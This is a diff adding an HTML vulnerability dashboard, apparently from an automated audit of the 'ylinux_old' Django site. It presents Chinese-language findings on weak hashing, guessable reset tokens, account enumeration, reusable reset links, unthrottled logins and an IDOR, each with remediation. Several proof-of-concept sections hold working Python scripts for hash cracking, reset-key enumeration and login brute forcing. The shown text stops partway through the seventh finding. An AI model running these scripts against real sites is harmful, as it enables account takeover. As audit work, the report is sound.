@@ -1,0 +1,586 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SecAgent Vulnerability Dashboard</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; background:#0f172a; color:#e2e8f0; padding:20px; }
+.dashboard { max-width:1200px; margin:0 auto; }
+h1 { font-size:24px; margin-bottom:8px; color:#f1f5f9; }
+.subtitle { color:#94a3b8; margin-bottom:24px; font-size:14px; }
+
+/* Stats row */
+.stats { display:flex; gap:16px; margin-bottom:24px; flex-wrap:wrap; }
+.stat-card { background:#1e293b; border-radius:8px; padding:16px 20px; flex:1; min-width:150px; }
+.stat-card .num { font-size:32px; font-weight:700; }
+.stat-card .label { color:#94a3b8; font-size:12px; text-transform:uppercase; margin-top:4px; }
+
+/* Charts */
+.charts { display:flex; gap:24px; margin-bottom:24px; flex-wrap:wrap; }
+.chart-box { background:#1e293b; border-radius:8px; padding:16px; flex:1; min-width:280px; }
+.chart-box h2 { font-size:14px; color:#94a3b8; margin-bottom:12px; text-transform:uppercase; }
+.bar-row { display:flex; align-items:center; margin-bottom:6px; }
+.bar-label { width:70px; font-size:12px; color:#94a3b8; text-align:right; padding-right:8px; }
+.bar { height:22px; border-radius:4px; display:flex; align-items:center; justify-content:flex-end; padding-right:8px; font-size:12px; font-weight:600; color:#fff; min-width:24px; transition:width 0.3s; }
+.status-item { margin-bottom:6px; font-size:14px; }
+
+/* Filters */
+.filters { margin-bottom:20px; display:flex; gap:8px; flex-wrap:wrap; }
+.filter-btn { background:#1e293b; border:1px solid #334155; color:#94a3b8; padding:6px 14px; border-radius:20px; cursor:pointer; font-size:13px; transition:all 0.2s; }
+.filter-btn:hover, .filter-btn.active { background:#3b82f6; color:#fff; border-color:#3b82f6; }
+
+/* Cards */
+.card { background:#1e293b; border-radius:8px; padding:20px; margin-bottom:16px; border-left:4px solid #334155; }
+.card[data-severity="critical"] { border-left-color:#dc2626; }
+.card[data-severity="high"] { border-left-color:#ea580c; }
+.card[data-severity="medium"] { border-left-color:#ca8a04; }
+.card[data-severity="low"] { border-left-color:#2563eb; }
+.card-header { display:flex; gap:8px; align-items:center; margin-bottom:8px; flex-wrap:wrap; }
+.fid { font-family:monospace; color:#64748b; font-size:13px; }
+.severity-badge { padding:2px 10px; border-radius:12px; font-size:11px; font-weight:700; color:#fff; text-transform:uppercase; }
+.status-badge { padding:2px 10px; border-radius:12px; font-size:11px; font-weight:600; color:#fff; }
+.category-tag { background:#334155; padding:2px 10px; border-radius:12px; font-size:11px; color:#94a3b8; }
+.card h3 { font-size:16px; margin-bottom:8px; color:#f1f5f9; }
+.summary { color:#cbd5e1; font-size:14px; line-height:1.5; margin-bottom:12px; }
+.detail { font-size:13px; color:#94a3b8; margin-bottom:8px; line-height:1.5; }
+.detail strong { color:#cbd5e1; }
+.detail pre { background:#0f172a; padding:10px; border-radius:6px; overflow-x:auto; margin-top:4px; font-size:12px; color:#e2e8f0; white-space:pre-wrap; word-break:break-all; }
+.remediation { border-top:1px solid #334155; padding-top:8px; margin-top:12px; }
+.screenshot { margin:12px 0; }
+.screenshot img { max-width:100%; border-radius:6px; border:1px solid #334155; }
+.screenshot p { font-size:12px; color:#64748b; margin-top:4px; text-align:center; }
+.missing { color:#ef4444; font-style:italic; padding:20px; text-align:center; background:#1e293b; border-radius:6px; }
+.cvss-block { background:#0f172a; padding:12px; border-radius:6px; margin:8px 0; }
+.cvss-block code { display:block; margin-bottom:8px; color:#60a5fa; font-size:12px; word-break:break-all; }
+.cvss-table { width:100%; border-collapse:collapse; font-size:12px; }
+.cvss-table td { padding:4px 8px; border-bottom:1px solid #1e293b; vertical-align:top; }
+.cvss-table td:first-child { width:30px; color:#60a5fa; font-family:monospace; white-space:nowrap; }
+.cvss-table td:last-child { color:#cbd5e1; }
+.hidden { display:none; }
+</style>
+</head>
+<body>
+<div class="dashboard">
+  <h1>🛡️ SecAgent Vulnerability Dashboard</h1>
+  <p class="subtitle">ylinux_old Security Assessment · 14 findings · 21% verified with PoC evidence</p>
+  
+  <div class="stats">
+    <div class="stat-card"><div class="num" style="color:#f1f5f9">14</div><div class="label">Total Findings</div></div>
+    <div class="stat-card"><div class="num" style="color:#16a34a">3</div><div class="label">Verified (PoC)</div></div>
+    <div class="stat-card"><div class="num" style="color:#ca8a04">6</div><div class="label">Partial</div></div>
+    <div class="stat-card"><div class="num" style="color:#dc2626">5</div><div class="label">Unverified</div></div>
+  </div>
+  
+  <div class="charts">
+    <div class="chart-box">
+      <h2>By Severity</h2>
+      <div class="bar-row"><span class="bar-label">CRITICAL</span><div class="bar" style="width:0%;background:#dc2626">0</div></div><div class="bar-row"><span class="bar-label">HIGH</span><div class="bar" style="width:100%;background:#ea580c">8</div></div><div class="bar-row"><span class="bar-label">MEDIUM</span><div class="bar" style="width:75%;background:#ca8a04">6</div></div><div class="bar-row"><span class="bar-label">LOW</span><div class="bar" style="width:0%;background:#2563eb">0</div></div><div class="bar-row"><span class="bar-label">INFO</span><div class="bar" style="width:0%;background:#6b7280">0</div></div>
+    </div>
+    <div class="chart-box">
+      <h2>Verification Status</h2>
+      <div class="status-item"><span style="color:#16a34a">●</span> ✅ Verified: 3 (21%)</div><div class="status-item"><span style="color:#ca8a04">●</span> ⚠️ Partial: 6 (43%)</div><div class="status-item"><span style="color:#dc2626">●</span> ❌ Not Tested: 5 (36%)</div>
+    </div>
+  </div>
+  
+  <div class="filters">
+    <button class="filter-btn active" onclick="filterCards('all')">All (14)</button>
+    <button class="filter-btn" onclick="filterCards('critical')">Critical (0)</button>
+    <button class="filter-btn" onclick="filterCards('high')">High (8)</button>
+    <button class="filter-btn" onclick="filterCards('medium')">Medium (6)</button>
+    <button class="filter-btn" onclick="filterCards('verified')">✅ Verified</button>
+    <button class="filter-btn" onclick="filterCards('not_executed')">❌ Unverified</button>
+  </div>
+  
+  <div id="cards">
+    
+        <div class="card" data-severity="medium" data-category="authentication" data-status="not_executed">
+          <div class="card-header">
+            <span class="fid">F-001</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (5.8)</span>
+            <span class="status-badge" style="background:#dc2626">❌ Not Tested</span>
+            <span class="category-tag">authentication</span>
+          </div>
+          <h3>密码使用单轮 SHA1 + 5 位低熵盐（盐源自 random.random）存储（ASVS V2.4.1）</h3>
+          <p class="summary">自研 User.set_password 把口令存为 'sha1$<salt>$<hex>'，其中哈希函数是单轮 SHA1（get_hexdigest 的 sha1 分支，快哈希，非 bcrypt/scrypt/PBKDF2/argon2），盐仅取 5 个十六进制字符（16^5≈100 万取值），且盐来源于 Python 的 random.random()（Mersenne Twister，可预测、非 CSPRNG）。这使得数据库/备份一旦泄露，口令可被 GPU 以极高速度批量爆破；该哈希格式没有任何迭代成本，与 ASVS V2.4.1 要求的慢哈希 + 够长盐 + CSPRNG 盐相违背。此外 check_password 仍保留旧的『无 $ 的裸 md5 口令』兼容分支，说明系统中还可能存在无盐 MD5 口令。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 5.8/10.0</strong> <code>CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:N/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>High — 需要特定条件或竞争窗口</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>None — 不影响完整性</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 口令库泄露后，普通强度口令可在数分钟至数小时内被离线破解，攻击者可进一步登录用户账户（含 is_staff 后台账户）或复用口令攻击其它站点。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 代码审查：`User.set_password` 明文可见 `algo = 'sha1'` 与 `salt = get_hexdigest(algo, str(random.random()), str(random.random()))[:5]`，`get_hexdigest('sha1', ...)` 只做一次 `sha1(salt+password).hexdigest()`，无迭代因子。
+2) 假设取得一份用户记录（如通过 DEBUG=True 的调试页/备份文件），口令列为 `sha1$ab12c$0f3...`。
+3) 离线爆破伪代码：
+```python
+import hashlib
+enc = 'sha1$ab12c$0f3...'
+algo, salt, hsh = enc.split('$')
+for cand in wordlist:
+    if hashlib.sha1(salt + cand).hexdigest() == hsh:
+        print('cracked', cand); break
+```
+单轮 SHA1 在 GPU 上可达每秒数十亿次；5 位十六进制盐虽使预计算表空间放大 1,048,576 倍，但盐随记录一起泄露，按记录逐一爆破不受影响。
+4) 另注：`check_password` 对不含 `$` 的旧记录直接做 `md5('' + raw_password)` 比对（无盐 MD5），该类记录可直接查公开彩虹表。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [仅代码审查（read_file 逐行核实 app/account/models.py:50-76、228-250；settings.py 确认 AUTHENTICATION_BACKENDS 指向自研 ModelBackend，未使用 django.contrib.auth 的 PBKDF2 实现）] 未执行运行时验证。代码事实：`get_hexdigest` 仅支持 md5/sha1/crypt 三种单轮算法；`set_password` 固定 algo='sha1'，盐为 `random.random()` 派生的 5 字符 hexdigest 切片；未发现任何 iterations/rounds 参数或 bcrypt/argon2/pbkdf2 引用。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 改用 Django 内置的 make_password/check_password（默认 PBKDF2-SHA256，可升级 argon2/bcrypt），至少 PBKDF2-SHA256 且迭代次数按当前推荐；盐使用 os.urandom/secrets 生成且不小于 128 bit；彻底移除无盐 MD5 兼容分支并对存量口令做在线重哈希升级。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="authentication" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-002</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.4)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">authentication</span>
+          </div>
+          <h3>密码重置/激活令牌仅 20 bit 熵且由 non-CSPRNG 构造，可被枚举接管账户（ASVS V3.2.1）</h3>
+          <p class="summary">密码重置/注册激活令牌不是用 CSPRNG 生成的：activation_key = sha1(salt + email)，而 salt 仅为 sha1(str(random.random())).hexdigest()[:5]（最大 20 bit）。由于 key 完全由『20 bit 盐 + 公开邮箱』决定，攻击者可在本地枚举全部 2^20 个候选 key，逐个请求 /account/password/reset/<key>/，命中即可直接为任意用户重设密码（该端点不要求原口令、不校验会话）。随机源 random.random() 为 Mersenne Twister，非密码学安全；外层 sha1 对『猜盐』的离线穷举毫无保护作用。同期会话 key 已使用 random.SystemRandom（app/sessions/backends/base.py:17-20），可见自研代码知道该区别，但令牌流程未采用。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.4/10.0</strong> <code>CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>High — 需要特定条件或竞争窗口</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 攻击者可对任意已注册邮箱预测出有效的密码重置 key，绕过不知原口令直接重置任意用户（含 admin/超级用户）的密码并接管账户。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 代码事实：key = sha1(salt + email)，salt = sha1(str(random.random())).hexdigest()[:5] → 5 个 hex 字符（16^5 = 1,048,576 种，20 bit 熵），随机源为 Mersenne Twister（非 CSPRNG）。
+2) 触发 key 生成：
+```
+POST /account/password/reset/    email=victim@example.com
+```
+3) 本地枚举 2^20 个候选 key，逐个 GET 探测：
+```python
+import hashlib, itertools, requests
+email = b'victim@example.com'
+for tup in itertools.product('0123456789abcdef', repeat=5):
+    key = hashlib.sha1(''.join(tup).encode() + email).hexdigest()
+    r = requests.get('http://target/account/password/reset/%s/' % key, allow_redirects=False)
+    if r.status_code == 200:      # 命中：返回 SetPasswordForm
+        print('HIT', key); break
+```
+4) 实测对照：未命中时 GET /account/password/reset/deadbeef.../ 返回 403『错误的 Key』；命中则为 200 并渲染含 new_password1/new_password2 的表单，提交即完成重置（视图不校验原口令）。平均需约 50 万次探测，站内无限流。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [混合：代码审查（read_file 核实 models.py:361-369、424-430；views.py:201-223；urls.py:12-13）+ http_probe 只读 GET 验证端点行为（未执行 2^20 枚举，因会向目标站发送百万级请求，属破坏性操作）] 代码：令牌熵源写死为 sha_constructor(str(random.random())).hexdigest()[:5]，app/account 下无 os.urandom/secrets/get_random_string（grep 仅 3 处 random.random，全为盐）。http_probe：GET /account/password/reset/ -> 200（重置申请表单）；GET /account/password/reset/deadbeefdeadbeefdeadbeefdeadbeefdeadbeef/ -> 403，正文『<h1>错误的 Key ： deadbeef... </h1>』，证实端点仅凭 URL 中的 key 查表；未命中/命中可通过 403 vs 200 明确区分，存在可枚举预言机。完整枚举未执行。</div>
+          <div class="screenshot"><img src="evidence/account_password_reset_http_probe.txt" alt="说明：本环境未提供浏览器截图工具，此路径指向 http_probe 只读响应的文本证据记录（内容已引在 dynamic_evidence 与 observed 字段），非浏览器截图。" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: evidence/account_password_reset_http_probe.txt</p>'"><p>说明：本环境未提供浏览器截图工具，此路径指向 http_probe 只读响应的文本证据记录（内容已引在 dynamic_evidence 与 observed 字段），非浏览器截图。</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 使用 secrets.token_hex(32)/os.urandom(32) 生成 256-bit 不可预测令牌；不得用『公开邮箱 + 短盐哈希』构造令牌；将令牌与用户/用途绑定并存库，加过期时间、一次性使用与频率限制。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="authentication" data-status="not_executed">
+          <div class="card-header">
+            <span class="fid">F-003</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (5.3)</span>
+            <span class="status-badge" style="background:#dc2626">❌ Not Tested</span>
+            <span class="category-tag">authentication</span>
+          </div>
+          <h3>登录/注册/密码重置响应区分账户存在与激活状态（ASVS V2.5.3）</h3>
+          <p class="summary">多个认证端点向未认证用户泄露账户存在性：1) password_reset_request 对不存在邮箱返回 NOT_EXIST_EMAIL『该 Email 还未注册用户』，对存在邮箱返回『重置密码链接已经发送』；2) request_register 区分『重复申请』与『该用户已经成功加入 YLinux』；3) 登录流程区分『用户名或密码不正确』与『此账户未激活！』（以及 HTTP 403 HttpResponseForbidden）；ajax_login 同样以 403 与错误文案区分未激活。攻击者可无成本批量枚举站点邮箱与已激活账户名单。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 5.3/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>None — 不影响完整性</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 攻击者可批量枚举站点注册邮箱/用户名是否存在以及是否已激活，为定向口令爆破、钓鱼、密码重置攻击（结合 F-002 的 20 bit 令牌枚举）提供精确目标列表；同时泄露社区成员名单。</div>
+          <div class="detail"><strong>PoC:</strong><pre>场景 A — 邮箱枚举（密码重置申请）：
+```
+POST /account/password/reset/    email=exist@example.com
+  -> 页面显示『重置密码链接已经发送到邮件： exist@example.com』
+POST /account/password/reset/    email=nobody@example.com
+  -> 页面显示『此邮件未被注册： nobody@example.com』（NOT_EXIST_EMAIL 分支）
+```
+场景 B — 用户名/激活状态枚举（登录表单）：
+```
+POST /account/login/  username=nobody&password=x
+  -> 表单错误：用户名或者密码不正确，注意区分大小写！
+POST /account/login/  username=real_but_inactive&password=x
+  -> 表单错误：此账户未激活！ 或直接 HTTP 403『用户未被激活，请联系管理员：ylinux.admin@gmail.com』
+```
+场景 C — 注册邮箱枚举（GET 页面已核实存在，表单位于 templates/account/request_register.html:23-26）：对已申请过的邮箱返回『不要使用同一个 Email 重复申请注册！』，对已注册用户返回『该用户已经成功加入 YLinux ！』，对全新邮箱则发送邮件。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（read_file：account/views.py 全文、account/forms.py:79-96、templates/account/password_reset_request.html、request_register.html、login.html）+ http_probe 只读验证入口存在] http_probe：GET /account/login/ -> 200（表单 action=/account/login/，method=post，无 csrf_token）；GET /account/password/reset/ -> 200（含 email 输入框）；GET /account/register/<payload>/ -> 403『错误的 Key』（账号激活端点存在）。未执行 POST 验证（http_probe 工具仅允许只读 GET/HEAD，POST 为写入类请求），因此分叉文案由代码核实：views.py:176-180 返回 NOT_EXIST_EMAIL 分支，views.py:71-83 返回两种不同 REASON，forms.py:86-89 抛出两种不同 ValidationError，views.py:40 与 244 返回 403 文案。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 所有失败分支统一返回同一通用文案与同一状态码（如『如果该邮箱已注册，我们已发送一封邮件』），不在响应中区分用户不存在/未激活/密码错误；登录失败统一提示『用户名或密码不正确』，未激活状态仅在邮件通知中告知；并加枚举频率限制。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="authentication" data-status="not_executed">
+          <div class="card-header">
+            <span class="fid">F-004</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.4)</span>
+            <span class="status-badge" style="background:#dc2626">❌ Not Tested</span>
+            <span class="category-tag">authentication</span>
+          </div>
+          <h3>密码重置令牌无过期且可重复使用（ASVS V2.3.1）</h3>
+          <p class="summary">密码重置令牌既无过期校验也不一次性：1) send_activation_email 把 expiration_days=3 仅传入模板上下文，全库无任何代码对比 Register.updated 与当前时间；2) password_reset 视图验证成功后只调用 form.save() 改口令，完全不动 Register.activation_key，因此同一个重置链接可无限次重复使用；3) 注册激活分支虽然在成功后把 key 置为 'ALREADY_ACTIVATED'，但同表被密码重置复用，两套流程的失效语义不一致。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.4/10.0</strong> <code>CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>High — 需要特定条件或竞争窗口</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任何已使用过的重置链接（长期滞留在邮箱/日志/代理/浏览器历史中）可在任意时间被重复利用，反复重设该用户密码并持续接管账户；Register.updated 字段虽存在却从未被用于过期判断。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 代码事实：Register 模型有 `updated = DateTimeField(auto_now=True)`，但全库搜不到任何过期比对；`expiration_days` 仅作为 ctx_dict 键出现（models.py:411-412），不参与任何逻辑。
+2) 重复使用步骤：
+```
+# 第一次（受害者或攻击者）重置
+POST /account/password/reset/<key>/  new_password1=AAA&new_password2=AAA  -> PASSWORD_RESET_DONE
+# 第二次：同一个 key 再次访问，仍然能拿到重置表单
+GET  /account/password/reset/<key>/  -> 200（key 未被置为 ALREADY_ACTIVATED，也未删除）
+POST /account/password/reset/<key>/  new_password1=BBB&new_password2=BBB  -> 再次设置成功
+```
+3) 对照：注册激活分支（create_activate_user）成功后会把 key 置为 ALREADY_ACTIVATED，而 password_reset 成功分支仅 form.save() 后 return，完全不动 Register 记录。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（read_file：account/models.py:374-430、account/views.py:201-223、account/forms.py:166-170；全库 search expiration_days / ACTIVATED / updated 确认无时效校验）+ http_probe 只读确认端点无过期分支] search 结果：`expiration_days` 全库仅 1 处（models.py:412，仅写入 ctx_dict，无后续使用）；`ACTIVATED` 仅 2 处（models.py:383 写入、392 定义）；Register.updated 声明于 models.py:396（auto_now=True）但无任何视图比对时间。views.py:217-221 成功分支仅 form.save() 后 return PASSWORD_RESET_DONE，无 key 失效逻辑。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 使用独立的重置令牌表，带 expires_at（15–60 分钟）与 used 字段；每次验证先检查是否过期、是否已用；验证成功后立即失效令牌（删除或置哨兵）；并在重置成功后向用户邮箱发安全通知。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="authentication" data-status="not_executed">
+          <div class="card-header">
+            <span class="fid">F-005</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (6.4)</span>
+            <span class="status-badge" style="background:#dc2626">❌ Not Tested</span>
+            <span class="category-tag">authentication</span>
+          </div>
+          <h3>登录与 AJAX 登录接口无速率限制/账户锁定，可无限速爆破（ASVS V2.1.7）</h3>
+          <p class="summary">站内登录入口（/account/login/ajax/、/account/login/、/admin/login/）均无任何速率限制、失败计数、账户锁定或验证码，也无响应延时。ajax_login 甚至不校验 is_active、不要求 test cookie，直接 POST 即可无限次尝试口令；admin 后台登录同样无限制。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 6.4/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 攻击者可不限速地对任意账号进行在线口令爆破（结合 F-001 的弱哈希、F-003 的账户枚举可获得有效用户名），且 admin.views.login 同样无限流，可被爆破以获得 is_staff 后台权限。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 代码审查：`admin.views.login`、`account.views.ajax_login`、`account.views.login` 均直接调用 `authenticate()`；全库搜索 `ratelimit|rate_limit|failed_attempt|lockout|captcha|throttle` 零命中；User 模型无 failed_attempts / locked_until 字段（`last_login` 仅在成功登录时写入，且被 auto_now 覆盖）。
+2) 爆破复现（概念，本环境未执行写入请求以避破坏）：
+```python
+import requests
+for pw in open('top1000.txt').read().split():
+    r = requests.post('http://target/account/login/ajax/',
+                      data={'username':'admin','password':pw})
+    if '用户名或密码错误' not in r.text:
+        print('HIT', pw); break
+```
+`ajax_login` 在 GET 已实测返回 200（动态证据），POST 分支无限流。
+3) 另一侧面：`admin.views.login`（已列为证据）同样无频率限制、无 CSRF 校验，可自动化爆破获取 is_staff。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（read_file: admin/views.py:48-70、account/views.py:227-236、account/backends.py:19-25；全库 search ratelimit/rate_limit/failed_attempt/lockout/captcha/throttle 零命中）+ http_probe 只读确认端点存在] search: `ratelimit|rate_limit|failed_attempt|lockout|captcha|throttle` 全库零命中；`last_login` 仅在登录成功时写入（account/__init__.py:63），无失败计数。http_probe: GET /account/login/ajax/ -> 200『ajax_login: Just for POST!』；GET /account/login/ -> 200（表单无验证码）。未执行爆破（属负载行为，且 http_probe 仅允许 GET/HEAD）。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 引入登录频率限制（按 IP + 用户名，如 django-axes 或缓存计数）；失败 N 次后临时锁定/递增延时；引入验证码；记录并告警异常登录尝试；统一失败响应并加固定延时。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="access_control" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-006</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.1)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>editPostAJAX 无归属校验，任意登录用户可篡改他人帖子（ASVS V4.2.1）</h3>
+          <p class="summary">wiki.views.editPostAJAX 只挂了 @login_required，完全没有对 post.user 的归属校验，直接根据 URL 中的 postID 取出任意帖子并把 post.body 覆写后 save()。同文件内相邻的 del_post / manage_topic 都做了 `post.user != request.user` 检查，此处遗漏，构成对象级授权失效（IDOR）：任意登录用户可修改全站任意帖子，并连带重写 topic.last_post / catalog.last_post。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.1/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 任意登录用户可逐次修改全站任意帖子（包括他人发布的技术文档回复、管理员公告）的正文，并把 topic/catalog 的 last_post 指针指向被篡改帖子，造成内容篡改、栽赃、钓鱼链植入。</div>
+          <div class="detail"><strong>PoC:</strong><pre>1) 用任意普通账号登录（注册即可）。
+2) 读取目标帖子原文（GET 分支也仅要求登录）：
+```
+GET /wiki/post/5/editAJAX/
+-> 200，渲染 editPostAJAX.html，包含 post 对象（post.body 等）
+```
+3) 篡改：
+```
+POST /wiki/post/5/editAJAX/
+Content-Type: application/x-www-form-urlencoded
+
+body=此帖已被改写成任意内容
+```
+4) 预期结果：post.body 被覆盖并 save()，返回 method=POST；同时 topic.last_post / catalog.last_post 被重写。全程不校验 post.user。
+5) 反向对照：同条件下 /wiki/post/5/delete/ 会因 `post.user != request.user` 返回 403『您没有这个权限！』，证明作者知道要有归属校验，仅 editPostAJAX 遗漏。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（read_file: wiki/views.py:237-283 与 447-467 对比）+ http_probe 只读验证端点仅需登录] http_probe: GET /wiki/post/1/editAJAX/ -> 302，Location: /account/login/?next=/wiki/post/1/editAJAX/，证明仅 @login_required 拦截；登录后的授权逻辑按代码为空白。未执行登录后 POST（工具不支持写请求）。</div>
+          <div class="screenshot"><img src="evidence/F-006_editPostAJAX_302_http_probe.txt" alt="说明：本环境未提供浏览器截图工具；此路径指向 http_probe 只读响应的文本证据记录（内容见 observed），非浏览器截图。" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: evidence/F-006_editPostAJAX_302_http_probe.txt</p>'"><p>说明：本环境未提供浏览器截图工具；此路径指向 http_probe 只读响应的文本证据记录（内容见 observed），非浏览器截图。</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 在 editPostAJAX 中增加与 del_post 一致的归属校验：`if post.user != request.user and not request.user.has_perm('ydata.edit_topic'): return HttpResponseForbidden(...)`；同时为该端点加 CSRF 保护与 POST-only 限制。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="access_control" data-status="verified">
+          <div class="card-header">
+            <span class="fid">F-007</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (5.3)</span>
+            <span class="status-badge" style="background:#16a34a">✅ Verified</span>
+            <span class="category-tag">access_control</span>
+          </div>
+          <h3>DEBUG=True + static.serve(show_indexes=True)：匿名目录列举，主题源稿可直接下载（ASVS V4.4.2）</h3>
+          <p class="summary">settings.py 中 DEBUG=True，urls.py 仅在 DEBUG 时注册 django.views.static.serve(document_root=MEDIA_ROOT, show_indexes=True)，导致 /ymedia/ 及其子目录可被匿名目录列举。实测 /ymedia/ydata/topics/ 直接列出 41 个主题文件（1.src–20.src 与 1.html–20.html），而主题正文本应受 Catalog.groups 组可见性与 hidden/recycled 标志控制。附件目录在测试环境尚不存在，但 upload_single_file 会将上传文件写入 MEDIA_ROOT/ydata/attachments，一旦有上传即可被同样列举。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 5.3/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:N/A:N</code>
